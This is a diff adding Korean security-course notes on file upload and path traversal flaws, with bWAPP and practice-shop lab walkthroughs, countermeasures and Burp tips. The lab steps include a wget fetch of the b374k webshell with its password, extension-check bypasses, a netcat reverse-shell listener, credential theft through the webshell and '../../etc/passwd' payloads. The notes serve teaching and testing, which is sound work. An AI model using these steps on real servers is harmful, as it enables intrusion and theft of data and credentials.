@@ -299,6 +299,33 @@
   - [입력값 검증 (Input Validation)](#입력값-검증-input-validation)
   - [Prepared Statement (SQL 바인딩)](#prepared-statement-sql-바인딩)
   - [화이트리스트 기반 쿼리 구조 통제](#화이트리스트-기반-쿼리-구조-통제)
+- [📤 **파일 업로드**](#-파일-업로드)
+  - [🐝 bee-box 실습](#-bee-box-실습-2)
+    - [Other bugs... \> Unrestricted File Upload](#other-bugs--unrestricted-file-upload)
+      - [level: low](#level-low-8)
+      - [level: medium](#level-medium-3)
+      - [level: high](#level-high-1)
+  - [굿모닝샵 실습](#굿모닝샵-실습-1)
+  - [**데이터 탈취 실습**](#데이터-탈취-실습)
+  - [**공격 유형**](#공격-유형)
+  - [**파일 업로드 취약점이 발생할 수 있는 조건**](#파일-업로드-취약점이-발생할-수-있는-조건)
+  - [**대응 방안**](#대응-방안-4)
+- [📥 **파일 다운로드 \& 경로 조작**](#-파일-다운로드--경로-조작)
+  - [**공격 방식**](#공격-방식)
+    - [**상대 경로 조작**](#상대-경로-조작)
+    - [**절대 경로 조작**](#절대-경로-조작)
+    - [**파일 이름 + 경로 분리 구조 악용**](#파일-이름--경로-분리-구조-악용)
+  - [🐝 bee-box 실습](#-bee-box-실습-3)
+    - [A7 \> Directory Traversal - Files](#a7--directory-traversal---files)
+      - [level: low](#level-low-9)
+      - [level: medium](#level-medium-4)
+      - [level: high](#level-high-2)
+  - [**공격 결과**](#공격-결과)
+  - [**대응 방안**](#대응-방안-5)
+- [Burp 추가 기능](#burp-추가-기능)
+  - [필요하지 않은 요청 걸러내기](#필요하지-않은-요청-걸러내기)
+  - [https 인증서 설치하기](#https-인증서-설치하기)
+  - [Lanius](#lanius)
 
 # ⚙️ 환경 구성
 
@@ -4887,3 +4914,228 @@ cursor.execute(f"SELECT * FROM users ORDER BY {sort}")
 - 구조(Structure) → **화이트리스트 검증**
 
 가장 근본적인 대응 방안은 prepared statement를 사용하는 것이며, 추가로 입력값 검증을 함께 적용하면 더 안전하다.
+
+# 📤 **파일 업로드**
+
+- 웹 서비스 첨부 파일 기능과 환경 설정 미흡을 이용하여 악의적인 스크립트가 포함된 파일을 업로드한 후에 웹 서버에 침투하는 공격
+- 공격자는 서버 사이드 스크립트를 이용하여 웹쉘(WebShell) 제작
+    - **서버 사이트 스크립트 언어** : PHP, JSP, NET, ASP 등
+    - **웹쉘(WebShell)** : 원격에서 웹 서버를 제어하기 위한 목적으로 제작되었으나, 현재는 악성코드로 분류하여 탐지
+- 게시판 첨부 파일, 이력서 첨부 파일, 이미지 첨부 파일, 파일 공유 기능 등에서 발생
+- 웹쉘(WebShell)은 직접 제작하거나, 외부 사이트에서 쉽게 구할 수 있음
+
+https://github.com/tennc/webshell
+
+![1797985921610](image/application_security/1797985921610.png)
+
+## 🐝 bee-box 실습
+
+### Other bugs... > Unrestricted File Upload
+
+#### level: low
+
+사진 업로드 했을 때 요청 확인
+![1797986435595](image/application_security/1797986435595.png)
+
+2. 디스크 > usr > share > webshells > php > simple-backdoor.php 업로드
+    ![1797986526903](image/application_security/1797986526903.png)
+
+3. 파일 확인
+    ![1797986585508](image/application_security/1797986585508.png)
+    ![1797986646051](image/application_security/1797986646051.png)
+
+#### level: medium
+
+- 블랙리스트(block) 방식: 허용되지 않는 것만 나열 → 우회 가능
+
+1. 기능 확인
+    ![1797988848282](image/application_security/1797988848282.png)
+    - php 파일을 업로드하면 파일 확장자가 허용되지 않는 형식임을 알 수 있다.
+    - `file upload php bypass` 확인해보기
+2. filename 을 b374k-2.8.php3으로 수정
+    ![1797989466169](image/application_security/1797989466169.png)
+
+#### level: high
+
+- 화이트리스트(allow) 방식: 허용되는 것만 나열
+
+## 굿모닝샵 실습
+
+**자유게시판에서 웹셀 업로드하기**
+
+- 글쓰기 할 때 intercept해서 확장자 검사 코드 삭제
+    ![1797990737135](image/application_security/1797990737135.png)
+- 글을 저장할 때 intercept해서 파일명 수정<br>
+    ![1797991033608](image/application_security/1797991033608.png)
+
+## **데이터 탈취 실습**
+
+- 테스트 웹쉘 파일 다운로드
+    
+    ```
+    wget https://raw.githubusercontent.com/tennc/webshell/refs/heads/master/php/b374k/b374k-2.8.php
+    ```
+- 파일 선택해서 업로드하기
+![1797987085186](image/application_security/1797987085186.png)
+- 비밀번호 입력해서 들어가기
+    ![1797987139732](image/application_security/1797987139732.png)
+    - 비밀번호: b374k
+- 화면 확인하기
+    ![1797987231969](image/application_security/1797987231969.png)
+- db 연결 접속 정보 찾기
+    1. login.php 파일 들어가기
+        - 확인할 곳이 두 곳이 있다.<br>
+            ![1797988331730](image/application_security/1797988331730.png)
+    2. admin/settings.php 파일 들어가기<br>
+        ![1797988374493](image/application_security/1797988374493.png)
+    3. 연결 완료
+        ![1797988458096](image/application_security/1797988458096.png)
+- Reverse Shell 하기
+    1. `nc -l -v -p 13123` 입력
+    2. `Go !` 클릭
+    3. 연결 확인
+        ![1797988573625](image/application_security/1797988573625.png)
+- 실제 점검할 때는 파일을 올리지는 않고 증명까지만 한다.
+
+## **공격 유형**
+
+- **데이터베이스 정보 탈취**
+    - 데이터베이스에 직접 공격을 할 수 없기 때문에, 웹 서버를 침투한 후 데이터베이스 연결 정보를 통해 접근
+- **근접 내부 네트워크 침투**
+    - 내부 시스템에 직접 공격을 할 수 없기 때문에, 웹 서버를 침투한 후 내부 시스템의 정보 획득
+    - 포트포워딩, 터널링 기법을 통해 공격자와 직접 연결
+
+## **파일 업로드 취약점이 발생할 수 있는 조건**
+
+1. **확장자 검증 미흡**
+    - 첨부 파일 기능에서 확장자 검증을 하지 않아, 서버 사이드 스크립트 파일(예: .php, .asp, .jsp 등)의 업로드가 가능해야 함
+2. **첨부 파일의 경로 인식**
+    - 업로드된 파일의 **절대 경로**를 공격자가 알아낼 수 있어야 함
+    - 첨부 파일 경로를 파라미터로 받는다고 하면 웹셀이 실행되지 않는다.
+3. **서버 사이드 스크립트 실행 가능**
+    - 업로드된 디렉토리에서 서버 사이드 스크립트가 실행될 수 있도록 설정되어 있어야 함
+
+## **대응 방안**
+
+- 사용자 입력 값에 대한 검증이 필요하다.
+- **화이트 리스트 방식**으로 확장자를 검증해야 한다.
+    - 이미지 업로드 기능이라면 png, jpg 등과 같은 이미지 확장자만 업로드 되도록 검증해야 한다.
+- 업로드 경로에 대해 검증해야 한다.
+    - 기존 업로드 되는 경로에 서버 측 스크립트가 실행되지 않더라도, 경로 변조로 서버 측 스크립트가 실행되는 경로에 업로드를 할 수 있기 때문에 경로를 검증해야 한다.
+- 업로드 파일 이름을 서버에서 UUID 생성과 같이 임의의 문자열로 생성
+- 파일 업로드되는 경로에 실행 권한 제거(최소 권한 원칙)
+
+# 📥 **파일 다운로드 & 경로 조작**
+
+- 파일 다운로드 기능에서 사용자가 지정한 경로 또는 파일명 파라미터에 대한 검증이 미흡하여, 서버가 **허용한 범위를 벗어난 내부 파일에 접근 및 탈취**할 수 있는 취약점
+- 주로 URL 파라미터를 통해 파일 경로 또는 파일명을 직접 지정하는 기능에서 발생
+- 이때 상위 디렉터리로 이동해 인가되지 않은 경로에 접근하는 기법을 **경로 조작(Path Traversal / Directory Traversal)**이라 하며, 공격자는 `../`, `..\`, `/` 등을 이용해 지정된 다운로드 경로를 벗어나 접근을 시도함
+
+![1797985981432](image/application_security/1797985981432.png)
+
+## **공격 방식**
+
+### **상대 경로 조작**
+    - `../`, `..\` 등을 사용해 상위 디렉터리로 이동하며, 다운로드 대상 디렉터리를 벗어나 서버 내 임의의 파일에 접근함
+    
+    ```
+    download.php?file=../../../../etc/passwd
+    ```
+    
+### **절대 경로 조작**
+    - 파라미터에 내부 파일의 절대경로를 직접 삽입 (`/etc/passwd` 등).
+    
+    ```
+    download.php?file=/etc/passwd
+    ```
+    
+### **파일 이름 + 경로 분리 구조 악용**
+    - 경로와 파일 이름이 분리되어 전달되는 경우, 각각 독립적으로 조작 가능성이 존재
+    
+    ```
+    download.php?file_path=upload&file_name=../../../config.php
+    ```
+
+## 🐝 bee-box 실습
+
+- ../ 여러 번 입력하면 root directory로 이동한다.
+    ![1797992058836](image/application_security/1797992058836.png)
+
+### A7 > Directory Traversal - Files
+
+#### level: low
+
+- 최상위 디렉토리로 이동하도록 경로를 수정한다. 거기서부터 etc/passwd 파일을 출력해본다. 출력이 된다면 취약점이 발생한 것이다.
+![1797992314493](image/application_security/1797992314493.png)
+
+- /etc/passwd 파일을 출력할 수 있다.
+![1797992411729](image/application_security/1797992411729.png)
+
+#### level: medium
+
+- 절대 경로(`/etc/passwd`)를 입력하면 데이터를 가져올 수 있다.
+![1797992612886](image/application_security/1797992612886.png)
+    - 상위 디렉토리로 이동시키고 /etc/passwd로 이동하는 것은 상대경로로 이동한 것이다. (e.g. `../../../../../../../../../../../../etc/passwd`)
+
+#### level: high
+
+- 파일 프로토콜을 사용하면 우회가 가능하다.
+    ![1797992964404](image/application_security/1797992964404.png)
+- 이유
+    - realpath에서 볼 때 file:///etc/passwd가 /var/www/bWAPP/file:///etc/passwd로 동작을 한다.
+
+## **공격 결과**
+
+- 내부 설정 파일 탈취 (`config.php`, `db.properties`, `.env` 등)
+- 시스템 파일 접근 (`/etc/passwd`, `boot.ini` 등)
+- 웹소스 코드 유출 (`index.php`, `db_conn.jsp` 등)
+- DB 연결 정보, 설정 파일, 애플리케이션 파일 등 중요 자산 탈취 가능
+
+## **대응 방안**
+
+- 사용자 입력 값 검증
+    - `/`, `\`, `../`, `..\` 등 상위 경로 문자 차단
+        - window에서는 백슬래시(`\`)를 경로로 사용한다.
+    - `..`, `%2e%2e`, URL 인코딩 등 경로 조작 시도 모두 대응 필요
+    
+    ```
+    /var/www/bWAPP/upload/   +   ../../../../etc/passwd
+    
+    /etc/passwd
+    ```
+
+- 다운로드 디렉터리 고정
+    - 서버 내부의 지정된 디렉터리에서만 파일을 검색하도록 함
+    - 사용자가 절대 경로를 지정할 수 없도록 처리함
+
+- 경로 + 파일명 분리 시 두 값 모두 검증
+    
+    ```
+    download?**file_path**=upload&**file_name**=boanproject.png
+    ```
+
+- 파일 다운로드 기능을 추측할 수 없게 설계
+    - 파일명을 직접 노출하거나, 디렉터리 구조가 보이도록 설계하지 않음
+    - 다운로드 파라미터 또는 엔드포인트를 브루트포싱 하기 어렵게 처리
+
+# Burp 추가 기능
+
+## 필요하지 않은 요청 걸러내기
+
+Target 을 설정하고 싶은데 방문한 사이트에서 특정 하나만 선택하고 싶은 경우에 사이트에서 오른쪽 클릭해서 Add to scope를 클릭하면 된다.
+![1797994080513](image/application_security/1797994080513.png)
+
+Add를 클릭해서 URL을 추가할 수도 있다.
+![1797994153982](image/application_security/1797994153982.png)
+
+target scope만 선택해서 선택한 URL만 필터링 할 수 있다.
+![1797994316758](image/application_security/1797994316758.png)
+
+## https 인증서 설치하기
+
+궁금하면 인터넷 검색하거나 Proxy > Intercept > Open browser를 클릭하면 된다.
+
+
+## [Lanius](https://lanius.app/)
+
+Burp와 같은 Proxy 도구이다.
